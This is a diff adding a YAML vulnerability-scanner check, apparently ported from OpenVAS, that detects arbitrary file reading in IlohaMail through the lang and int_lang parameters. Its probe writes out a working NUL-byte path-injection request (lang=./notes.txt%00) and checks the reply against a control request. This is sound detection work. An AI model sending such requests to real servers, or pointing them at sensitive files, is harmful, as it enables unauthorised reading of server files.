@@ -1,0 +1,102 @@
+# IlohaMail — arbitrary file access through the int_lang / lang parameter (no CVE)
+#
+# index.php?lang=./notes.txt%00 includes the named file, so a file of the application directory is output.
+#
+# Detection (QoD 75, category file-read): a verbatim HTTP/1.0 GET (tcp_connect, so %00 goes out untouched) asks
+# index.php in the web root and under /ilohamail, /IlohaMail and /webmail for ./notes.txt through int_lang and
+# lang; the part of the reply between </HEAD> and <BODY> must hold "New strings", the opening line of the notes
+# file. Control: the same request for an absent file must NOT, so a server that answers every request with that
+# text is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/ilohamail_arbitrary_file_access_via_lang.nasl (GPL-2.0-only).
+# Improvement: HTTP 200 anchoring and absent-file control request.
+uid: d09726e9-1987-49cb-8aea-0dfd8ecfa77a
+name: "IlohaMail lang parameter arbitrary file access"
+description: |
+  The int_lang and lang request parameters of IlohaMail index.php are used to include a language file without
+  validation, so a remote attacker can make the application output another file of the server by naming it with a
+  NUL byte terminator.
+
+  The test requests index.php with the parameter set to the application's own notes.txt file and reports the
+  server when the page head carries the notes file's content, while the same request for an absent file does not.
+  Only a file shipped with the application is read; nothing is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [ilohamail, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: t
+      over:
+        - {d: "", v: "int_lang"}
+        - {d: "", v: "lang"}
+        - {d: "/ilohamail", v: "int_lang"}
+        - {d: "/ilohamail", v: "lang"}
+        - {d: "/IlohaMail", v: "int_lang"}
+        - {d: "/IlohaMail", v: "lang"}
+        - {d: "/webmail", v: "int_lang"}
+        - {d: "/webmail", v: "lang"}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{t.d}}/index.php?{{t.v}}=./notes.txt%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{t.d}}/index.php?{{t.v}}=./{{g.ab}}.txt%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(\"New strings\")"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let h = pb.index_of("</HEAD>");
+      let seg = if h >= 0 { pb.sub_string(h) } else { "" };
+      let k = seg.index_of("<BODY>");
+      let seg = if k >= 0 { seg.sub_string(0, k) } else { seg };
+      let hit_p = (pb.starts_with("HTTP/1.0 200") || pb.starts_with("HTTP/1.1 200")) && seg.contains("New strings");
+      let ctl_dirty = cb.contains("New strings");
+      #{ hit: hit_p && c.connected == true && !ctl_dirty }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "IlohaMail lang parameter arbitrary file access"
+        description: "index.php output the application's notes.txt file selected through the lang / int_lang parameter with a NUL byte, while the same request for an absent file returned none of its content."
+        remediation: "Update IlohaMail to a release that validates the language parameter, and keep PHP from accepting NUL bytes in paths."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{t.d}}/index.php?{{t.v}}=./notes.txt%00 returned the file content in the page head"
+      stop: true
